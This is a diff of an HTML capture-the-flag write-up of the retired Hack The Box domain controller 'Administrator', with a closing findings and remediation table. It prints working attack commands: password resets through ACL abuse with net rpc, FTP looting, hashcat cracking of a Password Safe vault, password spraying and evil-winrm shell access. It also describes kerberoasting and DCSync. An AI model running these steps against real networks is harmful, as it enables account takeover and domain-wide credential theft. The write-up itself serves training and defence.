@@ -146,6 +146,11 @@ pre{max-width:100%}
 .draft-content pre.term{position:relative}
 .draft-content pre.term code .p{color:#e74c3c;font-weight:700}
 .draft-content pre.term code .c{color:#5a5a5a}
+.draft-content h3{color:#e74c3c;font:13px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;margin:22px 0 8px}
+.sv-table{background:#0d0d0d;width:100%;border-collapse:collapse;margin:10px 0;font-size:13px}
+.sv-table th{color:#e74c3c;font:11px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;text-align:left;padding:6px 10px;border-bottom:2px solid #e74c3c}
+.sv-table td{color:#c9c9c9;padding:7px 10px;border-bottom:1px solid #222;vertical-align:top}
+.sv-table td code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:12px}
 
     pre{scrollbar-width:thin;scrollbar-color:#7b241c #0d0d0d}
     pre::-webkit-scrollbar{height:8px;width:8px}
@@ -1225,7 +1230,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <div class="chips"><span>Active Directory</span><span>BloodHound</span><span>ACL abuse</span><span>Kerberoasting</span><span>Password Safe cracking</span><span>DCSync</span></div>
     </section>
     <div class="card">
-      <nav class="toc"><a href="#s1">Attack Path Graph</a><a href="#s4">Notes</a><a href="#achievement">Achievement</a><a href="#references">References</a></nav>
+      <nav class="toc"><a href="#s1">Attack Path Graph</a><a href="#s2">1. Reconnaissance</a><a href="#s3">2. Domain Enum</a><a href="#s4">3. FTP &amp; Emily</a><a href="#s5">4. Ethan &amp; DCSync</a><a href="#s6">Findings</a><a href="#achievement">Achievement</a><a href="#references">References</a></nav>
       <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: Administrator is a Medium-rated Windows Active Directory machine (domain controller) on Hack The Box, now retired. The write-up below documents the path from a supplied low-privilege account to full domain compromise. Flags and recovered passwords are redacted.</div>
       <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: Active Directory enumeration with BloodHound, ACL abuse, kerberoasting, offline password cracking, lateral movement and DCSync.</div>
       <div style="margin-top:10px;color:var(--muted);font-size:14px;"><strong>Status:</strong> Solved 16 Apr 2025, machine rank #6491, 845 XP. Retired machine.</div>
@@ -1287,99 +1292,111 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <div class="sv-node">[Administrator / DOMAIN]<span class="dim">root.txt</span></div>
 </div>
 <div class="sv-legend">[host / DC] &nbsp; {creds store} &nbsp; (domain account)</div>
-<div class="sv-d"><div class="sv-dn">01</div><div class="sv-dt">Supplied credentials for <code>olivia</code> + time sync enable Kerberos domain enumeration (ldeep, bloodhound-python).</div></div><div class="sv-d"><div class="sv-dn">02</div><div class="sv-dt"><code>GenericAll</code> on michael: targeted kerberoast does not crack and shadow credentials fail (no ADCS), so reset his password directly over SMB/RPC.</div></div><div class="sv-d"><div class="sv-dn">03</div><div class="sv-dt">michael can force-change benjamin's password.</div></div><div class="sv-d"><div class="sv-dn">04</div><div class="sv-dt">benjamin's FTP access exposes <code>Backup.psafe3</code> (Password Safe v3); hashcat cracks the master password.</div></div><div class="sv-d"><div class="sv-dn">05</div><div class="sv-dt">Exported entries spray into valid credentials for <code>emily</code> &rarr; WinRM shell + <code>user.txt</code>.</div></div><div class="sv-d"><div class="sv-dn">06</div><div class="sv-dt">emily's <code>GenericWrite</code> on ethan enables a targeted kerberoast; cracking the TGS yields ethan, whose <code>DCSync</code> rights dump the domain.</div></div>
+<div class="sv-d"><div class="sv-dn">01</div><div class="sv-dt">Supplied credentials for <code>olivia</code> + time sync enable Kerberos domain enumeration (ldeep, bloodhound-python).</div></div><div class="sv-d"><div class="sv-dn">02</div><div class="sv-dt"><code>GenericAll</code> on michael: targeted kerberoast does not crack and shadow credentials fail (the KDC rejects PKINIT), so reset his password directly over SMB/RPC.</div></div><div class="sv-d"><div class="sv-dn">03</div><div class="sv-dt">michael can force-change benjamin's password.</div></div><div class="sv-d"><div class="sv-dn">04</div><div class="sv-dt">benjamin's FTP access exposes <code>Backup.psafe3</code> (Password Safe v3); hashcat cracks the master password.</div></div><div class="sv-d"><div class="sv-dn">05</div><div class="sv-dt">Exported entries spray into valid credentials for <code>emily</code> &rarr; WinRM shell + <code>user.txt</code>.</div></div><div class="sv-d"><div class="sv-dn">06</div><div class="sv-dt">emily's <code>GenericWrite</code> on ethan enables a targeted kerberoast; cracking the TGS yields ethan, whose <code>DCSync</code> rights dump the domain.</div></div>
 </div>
 
-<p>1. Reconnaissance &amp; Initial Enumeration</p>
+      </div>
+    </section>
+    <section id="s2" class="card">
+      <h2>1. Reconnaissance &amp; initial enumeration</h2>
+      <div class="draft-content">
 <p>Target: administrator.htb (DC.administrator.htb, &lt;TARGET_IP&gt;)</p>
-<p>Port &amp; Service Scan</p>
+<h3>Port &amp; service discovery</h3>
 <p>A full TCP service/version scan against the target Domain Controller reveals open ports including 21 (FTP), 53 (DNS), 88 (Kerberos), 135 (MSRPC), 139 (NetBIOS), 389 (LDAP), 445 (SMB), 3268 (Global Catalog), and 5985 (WinRM), along with dynamic RPC/WCF ports:</p>
-<p>Bash</p>
 <pre class="term"><code><span class="p">$</span> nmap -sVC --version-all -T4 -Pn -vv -oA ./nmap/full_tcp_scan -p 21,53,88,135,139,389,445,464,593,636,3268,3269,5985,9389,47001,49664-49668,61892,62306,62311,62322,62336,62369 &lt;TARGET_IP&gt;</code></pre>
-<p>DNS &amp; Anonymous Checks</p>
+<h3>DNS &amp; anonymous checks</h3>
 <p>DNS queries (dnsrecon and gobuster dns) identify dc.administrator.htb and msdcs records, while zone transfer (AXFR) is refused:</p>
-<p>Bash</p>
-<pre class="term"><code><span class="p">$</span> dnsrecon -n &lt;TARGET_IP&gt; -d administrator.htb</code></pre>
-<pre class="term"><code><span class="p">$</span> gobuster dns -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -d administrator.htb -r &lt;TARGET_IP&gt;</code></pre>
+<pre class="term"><code><span class="p">$</span> dnsrecon -n &lt;TARGET_IP&gt; -d administrator.htb
+<span class="p">$</span> gobuster dns -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -d administrator.htb -r &lt;TARGET_IP&gt;</code></pre>
 <p>Unauthenticated/guest checks on FTP (21) and SMB (445) return login failures, disabled guest access, or STATUS_ACCESS_DENIED on shares and RID/user enumeration:</p>
-<p>Bash</p>
 <pre class="term"><code><span class="p">$</span> ftp -A ftp://anonymous:''@&lt;TARGET_IP&gt;
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u '' -p '' --shares
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u '' -p '' --rid-brute</code></pre>
-<p>Plaintext</p>
-<pre class="term"><code>[Attacker] --(FTP anon / SMB null/guest)--&gt; [DC :21, :445]</code></pre>
-<pre class="term"><code>+-- DNS (dnsrecon / gobuster) -------------&gt;+
-|
-+-- Result: Access Denied / Disabled / No Zone Transfer</code></pre>
-<p>2. Domain Enumeration &amp; Privilege Escalation (Olivia → Michael → Benjamin)</p>
+<pre class="term"><code>[Attacker] --(FTP anon / SMB null/guest)--&gt; [DC :21, :445]
+     |                                            |
+     +-- DNS (dnsrecon / gobuster) -------------&gt;+
+     |
+     +-- Result: Access Denied / Disabled / No Zone Transfer</code></pre>
+      </div>
+    </section>
+    <section id="s3" class="card">
+      <h2>2. Domain enumeration &amp; ACL abuse (Olivia &rarr; Michael &rarr; Benjamin)</h2>
+      <div class="draft-content">
 <p>Starting from the initial credentials (Olivia:################), we sync system time with the DC so Kerberos authentication succeeds, configure /etc/krb5.conf, and dump domain information with ldeep and bloodhound-python:</p>
-<p>Bash</p>
-<pre class="term"><code><span class="p">$</span> sudo ntpdate -u &lt;TARGET_IP&gt;</code></pre>
-<pre class="term"><code><span class="p">$</span> mkdir -p ldeep &amp;&amp; ldeep ldap -u "Olivia" -p "################" -d "administrator.htb" -s ldap://&lt;TARGET_IP&gt; all ldeep/</code></pre>
-<pre class="term"><code><span class="p">$</span> bloodhound-python -d administrator.htb -ns &lt;TARGET_IP&gt; -c all --zip -u "Olivia" -p "################"</code></pre>
+<pre class="term"><code><span class="p">$</span> sudo ntpdate -u &lt;TARGET_IP&gt;
+<span class="p">$</span> mkdir -p ldeep &amp;&amp; ldeep ldap -u "Olivia" -p "################" -d "administrator.htb" -s ldap://&lt;TARGET_IP&gt; all ldeep/
+<span class="p">$</span> bloodhound-python -d administrator.htb -ns &lt;TARGET_IP&gt; -c all --zip -u "Olivia" -p "################"</code></pre>
 <p>From group and ACL analysis:</p>
-<pre class="term"><code>olivia, michael, and emily belong to Remote Management Users.</code></pre>
-<pre class="term"><code>benjamin belongs to the custom Share Moderators group.</code></pre>
-<pre class="term"><code>ethan holds DCSync privileges over the domain.</code></pre>
-<p>Olivia → Michael (Testing Dead Ends &amp; Resetting Password)</p>
-<p>Olivia has GenericAll over michael. Testing targeted Kerberoasting on michael produces a TGS ticket that does not crack cleanly, and attempting shadow credentials (bloodyAD add shadowCredentials followed by gettgtpkinit.py) fails with KDC_ERR_PADATA_TYPE_NOSUPP because ADCS is not installed on the DC.</p>
+<pre class="term"><code>olivia, michael, and emily belong to Remote Management Users.
+benjamin belongs to the custom Share Moderators group.
+ethan holds DCSync privileges over the domain.</code></pre>
+<h3>Olivia &rarr; Michael (testing dead ends &amp; resetting the password)</h3>
+<p>Olivia has GenericAll over michael. Testing targeted Kerberoasting on michael produces a TGS ticket that does not crack cleanly. Attempting shadow credentials (bloodyAD add shadowCredentials followed by gettgtpkinit.py) fails with KDC_ERR_PADATA_TYPE_NOSUPP: the KDC does not accept the PKINIT pre-authentication that shadow-credential logins rely on. The error itself only shows that PKINIT is unsupported on this KDC, not why. The common cause is that no certificate services (ADCS) are deployed on the DC, but the evidence here does not by itself confirm that. Either way the shadow-credentials path is closed.</p>
 <p>Using GenericAll to reset michael's password directly succeeds:</p>
-<p>Bash</p>
 <pre class="term"><code><span class="p">$</span> net rpc password "Michael" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Olivia%################" -S "&lt;TARGET_IP&gt;"
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u "Michael" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
-<p>Michael → Benjamin</p>
+<h3>Michael &rarr; Benjamin</h3>
 <p>Enumerating outbound control from michael shows michael can force a password change on benjamin:</p>
-<p>Bash</p>
 <pre class="term"><code><span class="p">$</span> net rpc password "benjamin" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Michael%&lt;NEW_PASSWORD&gt;" -S "&lt;TARGET_IP&gt;"
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
-<p>Plaintext</p>
 <pre class="term"><code>Olivia (GenericAll)
--- Targeted Kerberoast -----&gt; [Ticket obtained, no crack]
--- Shadow Credentials (PKINIT) -&gt; [KDC_ERR_PADATA_TYPE_NOSUPP / No ADCS]</code></pre>
-<pre class="term"><code>+-- Password Reset (SMB/RPC) --&gt; [Success: michael]
-|
-+-- Force Change Password --&gt; [Success: benjamin]</code></pre>
-<p>3. FTP Loot, Backup.psafe3 Cracking &amp; Access as Emily</p>
-<p>Listing FTP (21) as benjamin uncovers Backup.psafe3 (a Password Safe v3 database). We mirror it locally with lftp and crack the master password with hashcat (-m 5200):</p>
-<p>Bash</p>
-<pre class="term"><code><span class="p">$</span> nxc ftp &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --ls</code></pre>
-<pre class="term"><code><span class="p">$</span> mkdir -p loot/ftp &amp;&amp; lftp &lt;TARGET_IP&gt; -u "benjamin,&lt;NEW_PASSWORD&gt;" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'</code></pre>
-<pre class="term"><code><span class="p">$</span> file loot/ftp/Backup.psafe3
-<span class="p">$</span> hashcat loot/ftp/Backup.psafe3 /opt/wordlists/rockyou.txt -m 5200</code></pre>
-<p>Exporting the database entries and extracting username:password pairs yields credentials for multiple users (including alexander, emily, and emma):</p>
-<p>Bash</p>
-<pre class="term"><code><span class="p">$</span> cat ./loot/Backup.txt | awk '{print $3":"$4}' | tail -n +2 | tee ./loot/Backup.txt.creds</code></pre>
-<p>Spraying the recovered passwords across enabled domain users confirms valid credentials for emily. Connecting over WinRM (5985) with evil-winrm gives shell access and user.txt:</p>
-<p>Bash</p>
-<pre class="term"><code><span class="p">$</span> evil-winrm -i &lt;TARGET_IP&gt; -u "emily" -p "################"
-<span class="p">$</span> type C:\Users\emily\Desktop\user.txt</code></pre>
+  |-- Targeted Kerberoast -----&gt; [Ticket obtained, no crack]
+  |-- Shadow Credentials (PKINIT) -&gt; [KDC_ERR_PADATA_TYPE_NOSUPP / PKINIT unsupported]
+  +-- Password Reset (SMB/RPC) --&gt; [Success: michael]
+                                         |
+                                         +-- Force Change Password --&gt; [Success: benjamin]</code></pre>
       </div>
     </section>
     <section id="s4" class="card">
-      <h2>Notes</h2>
-            <div class="draft-content">
-<pre class="term"><code><span class="c"># Flag: ################</span></code></pre>
-<p>Plaintext</p>
+      <h2>3. FTP loot, Backup.psafe3 cracking &amp; access as emily</h2>
+      <div class="draft-content">
+<p>Listing FTP (21) as benjamin uncovers Backup.psafe3 (a Password Safe v3 database). We mirror it locally with lftp and crack the master password with hashcat (-m 5200):</p>
+<pre class="term"><code><span class="p">$</span> nxc ftp &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --ls
+<span class="p">$</span> mkdir -p loot/ftp &amp;&amp; lftp &lt;TARGET_IP&gt; -u "benjamin,&lt;NEW_PASSWORD&gt;" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'
+<span class="p">$</span> file loot/ftp/Backup.psafe3
+<span class="p">$</span> hashcat loot/ftp/Backup.psafe3 /opt/wordlists/rockyou.txt -m 5200</code></pre>
+<p>Exporting the database entries and extracting username:password pairs yields credentials for multiple users (including alexander, emily, and emma):</p>
+<pre class="term"><code><span class="p">$</span> cat ./loot/Backup.txt | awk '{print $3":"$4}' | tail -n +2 | tee ./loot/Backup.txt.creds</code></pre>
+<p>Spraying the recovered passwords across enabled domain users confirms valid credentials for emily. Connecting over WinRM (5985) with evil-winrm gives shell access and user.txt:</p>
+<pre class="term"><code><span class="p">$</span> evil-winrm -i &lt;TARGET_IP&gt; -u "emily" -p "################"
+<span class="p">$</span> type C:\Users\emily\Desktop\user.txt
+<span class="c"># Flag: ################</span></code></pre>
 <pre class="term"><code>benjamin --(FTP :21)--&gt; Backup.psafe3 --(hashcat -m 5200)--&gt; Vault Creds
-|
-(Password Spray) v
-[emily] --(WinRM :5985)--&gt; user.txt</code></pre>
-<p>4. Lateral Movement to Ethan &amp; DCSync (Domain Compromise)</p>
-<p>From emily, ACL enumeration shows GenericWrite permissions over ethan, enabling a targeted Kerberoasting attack against ethan to request a service ticket and crack ethan's credentials offline.</p>
-<p>With valid credentials for ethan, we leverage ethan's DCSync rights over administrator.htb to replicate domain password hashes—including the Administrator account—completing full domain compromise.</p>
-<p>Plaintext</p>
+                                                                  |
+                                                   (Password Spray) v
+                                                               [emily] --(WinRM :5985)--&gt; user.txt</code></pre>
+      </div>
+    </section>
+    <section id="s5" class="card">
+      <h2>4. Lateral movement to ethan &amp; DCSync (domain compromise)</h2>
+      <div class="draft-content">
+<h3>ACL enumeration from emily</h3>
+<p>From emily, the ACL data collected during domain enumeration (ldeep and bloodhound-python in section 2) shows GenericWrite permissions over ethan. GenericWrite allows modifying attributes of ethan's account, which is what enables the next step.</p>
+<h3>Targeted Kerberoasting on ethan</h3>
+<p>Using the GenericWrite right, an SPN is set on ethan's account and a service ticket (TGS) is requested for it. The returned ticket is encrypted with ethan's password hash, so it can be cracked offline to recover ethan's credentials.</p>
+<h3>DCSync &amp; full domain compromise</h3>
+<p>With valid credentials for ethan, we leverage ethan's DCSync (replication) rights over administrator.htb to replicate the domain's password hashes, including the Administrator account, completing full domain compromise.</p>
+<p><em>Note: the exact commands for the targeted Kerberoast and the DCSync stage are not recorded in the notes; the steps above follow the documented attack path and are shown as a flow below.</em></p>
 <pre class="term"><code>emily --(GenericWrite)--&gt; set SPN on ethan --&gt; TGS Request --&gt; Crack Hash
-|
-v
-[ethan]
-|
-(DCSync Rights over Domain)
-v
-[Administrator NTLM Hash]</code></pre>
-<p>Mitigations &amp; Lessons Learned</p>
-<pre class="term"><code>Audit Delegated ACLs &amp; High-Privilege Rights: Periodically review GenericAll, GenericWrite, forced password-change permissions, and DCSync rights across AD objects, and remove unnecessary privileges.</code></pre>
-<pre class="term"><code>Keep Credential Vaults Off Shared/FTP Services: Do not store Password Safe (.psafe3) or similar credential databases on accessible network services with weak master passwords, and avoid password reuse across accounts.</code></pre>
-<pre class="term"><code>Harden Kerberos &amp; Service Accounts: Enforce strong, randomly generated passwords on all service/Kerberoastable accounts and monitor unusual SPN modifications or directory replication (DCSync) requests.</code></pre>
+                                                                    |
+                                                                    v
+                                                                [ethan]
+                                                                    |
+                                                     (DCSync Rights over Domain)
+                                                                    v
+                                                       [Administrator NTLM Hash]</code></pre>
+      </div>
+    </section>
+    <section id="s6" class="card">
+      <h2>5. Findings, severity &amp; remediation</h2>
+      <div class="draft-content">
+<table class="sv-table"><thead><tr><th>Finding</th><th>Severity</th><th>Impact</th><th>Remediation</th></tr></thead><tbody>
+<tr><td>Excessive delegated ACLs (<code>GenericAll</code>, forced password-change, <code>GenericWrite</code> chains)</td><td>High</td><td>Chained account takeover from one low-privilege account: password resets on michael and benjamin and a targeted kerberoast on ethan.</td><td>Audit delegated ACLs and high-privilege rights across AD objects periodically; remove unnecessary privileges.</td></tr>
+<tr><td>Credential vault (<code>Backup.psafe3</code>) exposed on FTP with a weak master password</td><td>High</td><td>Offline cracking (<code>hashcat -m 5200</code>) yields credentials for multiple domain users.</td><td>Keep Password Safe and similar credential databases off accessible network services and enforce strong master passwords.</td></tr>
+<tr><td>Password reuse across domain accounts</td><td>High</td><td>Recovered passwords spray into valid credentials for <code>emily</code> and a WinRM shell.</td><td>Avoid password reuse across users, applications, and privileged accounts.</td></tr>
+<tr><td>Kerberoastable account with a crackable password (<code>ethan</code>)</td><td>Medium</td><td>The requested TGS is cracked offline, exposing the account that holds replication rights.</td><td>Enforce strong, randomly generated passwords on service/Kerberoastable accounts and monitor unusual SPN modifications.</td></tr>
+<tr><td>DCSync (replication) rights held by a standard user (<code>ethan</code>)</td><td>Critical</td><td>Replication of all domain password hashes, including the Administrator account: full domain compromise.</td><td>Restrict replication rights to the accounts that require them and monitor directory replication (DCSync) requests.</td></tr>
+</tbody></table>
       </div>
     </section>
     <section id="achievement" class="card">
